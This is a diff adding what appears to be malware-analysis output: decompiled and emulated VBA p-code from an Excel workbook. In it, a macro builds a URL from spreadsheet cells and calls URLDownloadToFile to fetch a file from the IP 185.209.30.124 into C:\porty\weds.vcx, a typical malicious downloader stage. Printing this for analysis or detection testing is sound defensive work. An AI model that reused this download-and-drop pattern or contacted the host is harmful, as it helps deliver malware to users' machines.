@@ -1,0 +1,20 @@
+PCODE:project                                    , Decode          , project=1 source=344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183
+PCODE:ЭтаКнига                                  , Decode          , compiled_size=2094, body_size=262, lines=19, instructions=45
+PCODE:ЭтаКнига:0                                , Decompiled      , #If VBA7 Then
+PCODE:ЭтаКнига:1                                , Decompiled      , #If Win64 Then
+PCODE:ЭтаКнига:2                                , Decompiled      , #Else
+PCODE:ЭтаКнига:3                                , Decompiled      , #End If
+PCODE:ЭтаКнига:4                                , Decompiled      , #Else
+PCODE:ЭтаКнига:5                                , Decompiled      , #End If
+PCODE:ЭтаКнига:7                                , Decompiled      , #If VBA7 Then
+PCODE:ЭтаКнига:9                                , Decompiled      , #Else
+PCODE:ЭтаКнига:12                               , Decompiled      , #End If
+PCODE:ЭтаКнига:14                               , Decompiled      , imgsrc = ("http://" & Sheets("Docs").Range("A35"))
+PCODE:ЭтаКнига:15                               , Decompiled      , dlpath = Sheets("Docs").Range("R2")
+PCODE:ЭтаКнига:16                               , Decompiled      , URLDownloadToFile(0, imgsrc, dlpath, 0, 0)
+PCODE:ЭтаКнига:16                                , StringValue       , imgsrc -> "http://185.209.30.124/ds/11.gif"
+PCODE:ЭтаКнига:16                                , StringValue       , dlpath -> "C:\\porty\\weds.vcx"
+PCODE:ЭтаКнига:16                                , HostAction        , urlmon!URLDownloadToFileA(0, "http://185.209.30.124/ds/11.gif", "C:\\porty\\weds.vcx", 0, 0)
+PCODE:Лист1                                     , Decode          , compiled_size=805, body_size=14, lines=1, instructions=1
+PCODE:Лист2                                     , Decode          , compiled_size=805, body_size=14, lines=1, instructions=1
+PCODE:Лист3                                     , Decode          , compiled_size=805, body_size=14, lines=1, instructions=1
